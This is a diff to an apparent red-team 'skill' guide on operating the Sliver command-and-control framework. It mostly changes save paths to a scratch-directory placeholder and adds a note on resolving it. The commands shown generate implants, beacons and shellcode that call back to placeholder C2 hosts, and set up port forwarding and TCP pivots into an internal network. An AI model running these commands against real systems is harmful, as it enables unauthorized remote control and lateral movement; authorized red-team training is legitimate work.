@@ -20,6 +20,9 @@ nist_csf:
 mitre_attack:
 - T1071.001
 ---
+
+> Scratch paths in examples: before executing or saving a configuration, replace `<scratch-dir>` with an existing, authorized absolute temporary directory resolved by the running environment. In shell use its configured `TMPDIR`; in Python use `tempfile.gettempdir()`. For an external application, resolve one path visible to both processes. The placeholder is not a literal directory.
+
 # Operating Sliver C2
 
 > **Legal Notice:** This skill is for authorized security testing, red-team engagements, and educational purposes only. Operating a command-and-control framework against systems you do not own or lack explicit written authorization to test is illegal and may violate computer fraud, wiretap, and abuse statutes. Always work within a signed rules-of-engagement document.
@@ -141,26 +144,26 @@ sliver > jobs
 Generate a session implant pointing at your mTLS endpoint:
 
 ```
-sliver > generate --mtls teamserver.example.com:443 --os windows --arch amd64 --format exe --save /tmp/
+sliver > generate --mtls teamserver.example.com:443 --os windows --arch amd64 --format exe --save <scratch-dir>/
 ```
 
 Generate a **beacon** with jitter for asynchronous, lower-noise operation:
 
 ```
-sliver > generate beacon --mtls teamserver.example.com:443 --os windows --arch amd64 --seconds 60 --jitter 30 --save /tmp/
+sliver > generate beacon --mtls teamserver.example.com:443 --os windows --arch amd64 --seconds 60 --jitter 30 --save <scratch-dir>/
 ```
 
 Other useful formats and channels:
 
 ```
 # HTTPS beacon, shellcode format for injection
-sliver > generate beacon --http teamserver.example.com --os windows --arch amd64 --format shellcode --save /tmp/
+sliver > generate beacon --http teamserver.example.com --os windows --arch amd64 --format shellcode --save <scratch-dir>/
 
 # DNS implant for egress-restricted targets
-sliver > generate --dns c2.example.com. --os windows --format exe --save /tmp/
+sliver > generate --dns c2.example.com. --os windows --format exe --save <scratch-dir>/
 
 # Linux/macOS ELF/Mach-O implants
-sliver > generate --mtls teamserver.example.com:443 --os linux --arch amd64 --format elf --save /tmp/
+sliver > generate --mtls teamserver.example.com:443 --os linux --arch amd64 --format elf --save <scratch-dir>/
 
 # List and remove generated implant builds
 sliver > implants
@@ -255,7 +258,7 @@ sliver (SESSION) > portfwd add --bind 127.0.0.1:3389 --remote 10.0.5.20:3389
 
 # TCP pivot listener on the beachhead so deeper implants chain through it
 sliver (SESSION) > pivots tcp --bind 0.0.0.0:9898
-sliver > generate --tcp-pivot 10.0.5.10:9898 --os windows --format exe --save /tmp/
+sliver > generate --tcp-pivot 10.0.5.10:9898 --os windows --format exe --save <scratch-dir>/
 sliver (SESSION) > pivots                # list active pivot graph
 ```
 
